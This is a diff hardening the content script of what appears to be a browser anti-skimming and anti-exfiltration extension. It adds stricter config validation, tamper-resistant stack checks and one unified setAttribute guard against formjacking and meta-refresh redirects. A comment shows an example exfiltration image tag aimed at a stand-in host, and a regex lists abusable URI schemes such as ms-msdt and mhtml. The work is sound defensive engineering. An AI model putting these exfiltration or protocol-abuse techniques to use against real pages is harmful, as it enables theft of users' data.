@@ -48,6 +48,8 @@ import type { MainToIsolatedPayload, ResolvedLocale, RiskSignal } from '../share
   };
   const SafeJsonParse = JSON.parse;
   const SafeJsonStringify = JSON.stringify;
+  const SafeHasOwn = Object.prototype.hasOwnProperty;
+  const SafeFnCall = Function.prototype.call;
 
   // Safe property reader for sandboxed iframes (lacking `allow-same-origin`) where accessing
   // restricted getters like `navigator.serviceWorker` or `window.cookieStore` throws `SecurityError`.
@@ -101,9 +103,10 @@ import type { MainToIsolatedPayload, ResolvedLocale, RiskSignal } from '../share
     return fn;
   }
 
-  // Defeats hostile page scripts setting `Error.stackTraceLimit = 0` or `Error.prepareStackTrace = () => ''`
+  // Defeats hostile page scripts setting `Error.stackTraceLimit = 0`, `Error.prepareStackTrace = () => ''`,
+  // OR tampering with `Object.prototype.hasOwnProperty` to hide their custom `prepareStackTrace`!
   function getAuthenticCallStack(): string {
-    const hadCustomPrepare = Object.prototype.hasOwnProperty.call(SafeError, 'prepareStackTrace');
+    const hadCustomPrepare = SafeFnCall.call(SafeHasOwn, SafeError, 'prepareStackTrace');
     const savedPrepare = SafeError.prepareStackTrace;
     const savedLimit = SafeError.stackTraceLimit;
     try {
@@ -174,7 +177,18 @@ import type { MainToIsolatedPayload, ResolvedLocale, RiskSignal } from '../share
         ev.stopImmediatePropagation();
         const detail = (ev as CustomEvent).detail;
         if (!detail || detail.nonce !== authNonce) return;
-        if (detail.config) Object.assign(cfg, detail.config);
+        if (detail.config && typeof detail.config === 'object') {
+          const next = detail.config as Record<string, unknown>;
+          if (typeof next.enabled === 'boolean') cfg.enabled = next.enabled;
+          if (typeof next.trustedSite === 'boolean') cfg.trustedSite = next.trustedSite;
+          if (next.locale === 'en' || next.locale === 'zh_TW') cfg.locale = next.locale;
+          if (typeof next.overlayHijack === 'boolean') cfg.overlayHijack = next.overlayHijack;
+          if (typeof next.clipboardGuard === 'boolean') cfg.clipboardGuard = next.clipboardGuard;
+          if (typeof next.downloadGate === 'boolean') cfg.downloadGate = next.downloadGate;
+          if (typeof next.skimmerGuard === 'boolean') cfg.skimmerGuard = next.skimmerGuard;
+          if (typeof next.tokenExfilWarn === 'boolean') cfg.tokenExfilWarn = next.tokenExfilWarn;
+          if (typeof next.runtimeIsolation === 'boolean') cfg.runtimeIsolation = next.runtimeIsolation;
+        }
         if (typeof detail.tabRiskScore === 'number') {
           localTabRiskScore = Math.max(localTabRiskScore, detail.tabRiskScore);
         }
@@ -1669,16 +1683,17 @@ import type { MainToIsolatedPayload, ResolvedLocale, RiskSignal } from '../share
     if (!isActive('skimmerGuard') && !isActive('tokenExfilWarn')) return true;
 
     const targetDom = getRegistrableDomain(parsedTarget.hostname);
-    // Record cross-site endpoints already contacted by the page BEFORE any sensitive field is ever touched or read
+    // Record cross-site endpoints already contacted by first-party page scripts BEFORE any sensitive field is ever touched or read
     // (e.g. first-party observability collectors like Splunk/Datadog/Sentry and media CDNs like pbs.twimg.com).
-    // Once a sensitive field is populated or read, this set freezes so newly-introduced exfil domains can never enter.
+    // Rejects warmup calls initiated by untrusted cross-site scripts and freezes once a sensitive field is touched/read!
     if (
       targetDom &&
       !hasPopulatedSensitiveOnPage &&
       !hasSecretBeenReadOrKeylogged &&
       lastDirectSecretDomReadAt === 0 &&
       lastSensitiveInputEventAt === 0 &&
-      preSecretObservedDomains.size < 32
+      preSecretObservedDomains.size < 32 &&
+      findUntrustedCrossSiteCallerDomains(getAuthenticCallStack()).length === 0
     ) {
       preSecretObservedDomains.add(targetDom);
     }
@@ -2701,11 +2716,22 @@ import type { MainToIsolatedPayload, ResolvedLocale, RiskSignal } from '../share
     return true;
   }
 
+  // Initial form action snapshot store (declared here so the unified attribute guard has zero TDZ risk)
+  const formInitialAction = new WeakMap<HTMLFormElement, string>();
+
   function isElementAttributeAllowed(el: Element, rawName: string, rawValue: string): boolean {
-    if (!rawValue) return true;
     const lower = (rawName || '').toLowerCase();
+    // Snapshot original server-rendered form action BEFORE any script mutates action/formaction via setAttribute/setAttributeNS/setAttributeNode!
+    if (lower === 'action' || lower === 'formaction') {
+      snapshotFormAction(el);
+      return true;
+    }
+    if (!rawValue) return true;
     const tag = (el.tagName || '').toUpperCase();
     const val = String(rawValue);
+    if (tag === 'META' && lower === 'content' && (el.getAttribute('http-equiv') || '').toLowerCase() === 'refresh') {
+      return checkMetaRefreshAllowed(val);
+    }
     if (lower === 'ping' && (tag === 'A' || tag === 'AREA')) {
       return checkPingListAllowed(val);
     }
@@ -3377,18 +3403,7 @@ import type { MainToIsolatedPayload, ResolvedLocale, RiskSignal } from '../share
     }
   }
 
-  // Also guard inline `setAttribute('style', 'background: url(...)')`
-  const prevSetAttribute = Element.prototype.setAttribute;
-  try {
-    Element.prototype.setAttribute = cloakAsNative(function (this: Element, name: string, value: string): void {
-      if ((name || '').toLowerCase() === 'style' && value && !checkCssTextAllowed(String(value))) {
-        return;
-      }
-      return prevSetAttribute.call(this, name, value);
-    }, 'setAttribute');
-  } catch {
-    // Ignore
-  }
+  // Inline `setAttribute('style', ...)` is enforced inside the unified `isElementAttributeAllowed` wrapper above.
 
   // Web Worker / SharedWorker Off-Main-Thread Escape Guard +
   // Background Hidden-Tab / High-Risk-Tab Compute Hijacking Guard
@@ -4720,7 +4735,7 @@ import type { MainToIsolatedPayload, ResolvedLocale, RiskSignal } from '../share
   }, 'open');
 
   // Magecart Formjacking (`form.action` / `submitter.formAction` Action-Swap) & Programmatic Form Guard
-  const formInitialAction = new WeakMap<HTMLFormElement, string>();
+  // (`formInitialAction` WeakMap is hoisted above `isElementAttributeAllowed` for unified attribute handling)
 
   function snapshotFormAction(el: Element | null): void {
     if (!el) return;
@@ -4765,18 +4780,7 @@ import type { MainToIsolatedPayload, ResolvedLocale, RiskSignal } from '../share
   if (typeof HTMLButtonElement !== 'undefined') hookPreMutationFormSnapshot(HTMLButtonElement.prototype, 'formAction');
   if (typeof HTMLInputElement !== 'undefined') hookPreMutationFormSnapshot(HTMLInputElement.prototype, 'formAction');
 
-  const prevSetAttrForForm = Element.prototype.setAttribute;
-  try {
-    Element.prototype.setAttribute = cloakAsNative(function (this: Element, name: string, value: string): void {
-      const lower = (name || '').toLowerCase();
-      if (lower === 'action' || lower === 'formaction') {
-        snapshotFormAction(this);
-      }
-      return prevSetAttrForForm.call(this, name, value);
-    }, 'setAttribute');
-  } catch {
-    // Ignore
-  }
+  // `setAttribute('action' | 'formaction', ...)` is handled inside the unified `isElementAttributeAllowed` wrapper above.
 
   window.addEventListener(
     'focusin',
@@ -5632,22 +5636,8 @@ import type { MainToIsolatedPayload, ResolvedLocale, RiskSignal } from '../share
     }
   }
 
-  // Also guard post-insertion `meta.setAttribute('content', '0;url=...')` on `<meta http-equiv="refresh">`
-  const prevSetAttributeForMeta = Element.prototype.setAttribute;
-  try {
-    Element.prototype.setAttribute = cloakAsNative(function (this: Element, name: string, value: string): void {
-      if (
-        (this.tagName || '').toUpperCase() === 'META' &&
-        (name || '').toLowerCase() === 'content' &&
-        (this.getAttribute('http-equiv') || '').toLowerCase() === 'refresh'
-      ) {
-        if (value && !checkMetaRefreshAllowed(String(value))) return;
-      }
-      return prevSetAttributeForMeta.call(this, name, value);
-    }, 'setAttribute');
-  } catch {
-    // Ignore
-  }
+  // Post-insertion `meta.setAttribute('content', ...)` on `<meta http-equiv="refresh">` is enforced inside
+  // the unified `isElementAttributeAllowed` wrapper above (covering `setAttribute`, `setAttributeNS`, and `setAttributeNode`).
 
   // HTML Parser & DOM Injection Guard: `innerHTML`, `outerHTML`, `ShadowRoot.innerHTML`, `insertAdjacentHTML`
   // - Blocks `<img src="https://evil.xyz/p.gif?d=...">` / inline `url(...)` / `speculationrules` / `<meta refresh>` injected via HTML parser
@@ -5655,7 +5645,7 @@ import type { MainToIsolatedPayload, ResolvedLocale, RiskSignal } from '../share
   const FAST_HTML_FRAME_REGEX = /<(?:iframe|object)\b/i;
   const FAST_SPECULATION_REGEX = /speculationrules/i;
   const FAST_HTML_ALWAYS_INSPECT_REGEX =
-    /(?:<base\b|(?:search-ms|search|ms-msdt|ms-officecmd|ms-appinstaller|ms-cxh):)/i;
+    /(?:<base\b|(?:search-ms|search|ms-msdt|ms-officecmd|ms-appinstaller|ms-cxh|ms-its|its|mhtml):)/i;
 
   function inspectIncomingHtmlAllowed(html: string): boolean {
     if (!html || (html.indexOf('<') === -1 && html.indexOf('url(') === -1)) return true;
